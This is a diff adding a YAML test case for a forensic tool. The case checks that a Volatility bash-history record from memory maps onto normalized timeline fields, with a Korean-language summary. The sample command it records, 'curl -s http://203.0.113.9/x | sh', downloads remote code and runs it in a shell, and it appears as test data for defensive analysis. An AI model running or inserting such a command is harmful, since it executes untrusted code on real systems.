@@ -1,0 +1,36 @@
+mapping: mappings/memory/bash.yaml
+artifact: memory
+cases:
+- name: a bash command from memory
+  record:
+    PID: 900
+    Process: bash
+    CommandTime: '2022-10-22T10:11:12+00:00'
+    Command: curl -s http://203.0.113.9/x | sh
+    TreeDepth: 0
+    plugin: bash
+    cs_pid: 900
+    cs_name: bash
+    cs_created: '2022-10-22T10:11:12+00:00'
+    cs_command: curl -s http://203.0.113.9/x | sh
+    tool: volatility
+  expect:
+    host: null
+    channel: volatility
+    event_code: bash
+    lane: process
+    event_type: shell_command
+    columns:
+      pid: 900
+      process_name: bash
+      command_line: curl -s http://203.0.113.9/x | sh
+      event_code: bash
+      event_type: shell_command
+    attrs: {}
+    summary: '메모리의 bash 기록 pid 900: curl -s http://203.0.113.9/x | sh'
+    times:
+    - - cs_created
+      - executed
+      - '2022-10-22T10:11:12+00:00'
+      - auto
+    issues: []
